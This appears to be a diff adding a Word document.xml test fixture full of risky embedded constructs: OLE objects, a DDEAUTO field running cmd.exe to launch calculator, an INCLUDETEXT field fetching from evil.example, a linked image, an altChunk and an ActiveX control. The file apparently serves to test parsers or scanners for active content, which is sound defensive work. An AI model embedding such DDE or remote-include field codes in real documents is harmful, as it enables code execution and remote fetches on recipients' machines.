@@ -1,0 +1,15 @@
+<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships" xmlns:wp="http://schemas.openxmlformats.org/drawingml/2006/wordprocessingDrawing" xmlns:a="http://schemas.openxmlformats.org/drawingml/2006/main" xmlns:pic="http://schemas.openxmlformats.org/drawingml/2006/picture" xmlns:v="urn:schemas-microsoft-com:vml" xmlns:o="urn:schemas-microsoft-com:office:office">
+<w:body>
+<w:p><w:r><w:t>Before the objects.</w:t></w:r></w:p>
+<w:p><w:r><w:object><v:shape id="s1" style="width:10pt;height:10pt"><v:imagedata r:id="rIdImage"/></v:shape><o:OLEObject Type="Embed" ProgID="Excel.Sheet.12" r:id="rIdObject"/></w:object></w:r></w:p>
+<w:p><w:r><w:pict><v:shape><v:imagedata r:id="rIdImage"/></v:shape><o:OLEObject Type="Embed" ProgID="Package" r:id="rIdObject"/></w:pict></w:r></w:p>
+<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText xml:space="preserve"> DDEAUTO c:\\windows\\system32\\cmd.exe "/k calc" </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p>
+<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText xml:space="preserve"> INCLUDETEXT "https://evil.example/include.docx" </w:instrText></w:r><w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:t>last text</w:t></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p>
+<w:p><w:r><w:drawing><wp:inline><wp:extent cx="95250" cy="95250"/><wp:docPr id="2" name="Linked" descr="A linked picture"/><a:graphic><a:graphicData uri="http://schemas.openxmlformats.org/drawingml/2006/picture"><pic:pic><pic:blipFill><a:blip r:link="rIdFar"/></pic:blipFill></pic:pic></a:graphicData></a:graphic></wp:inline></w:drawing></w:r></w:p>
+<w:p><w:r><w:drawing><wp:inline><wp:extent cx="95250" cy="95250"/><wp:docPr id="3" name="Chart"/><a:graphic><a:graphicData uri="http://schemas.openxmlformats.org/drawingml/2006/chart"/></a:graphic></wp:inline></w:drawing></w:r></w:p>
+<w:altChunk r:id="rIdChunk"/>
+<w:p><w:r><w:control r:id="rIdObject" w:name="Button1"/></w:r></w:p>
+<w:p><w:r><w:t>After the objects.</w:t></w:r></w:p>
+</w:body>
+</w:document>
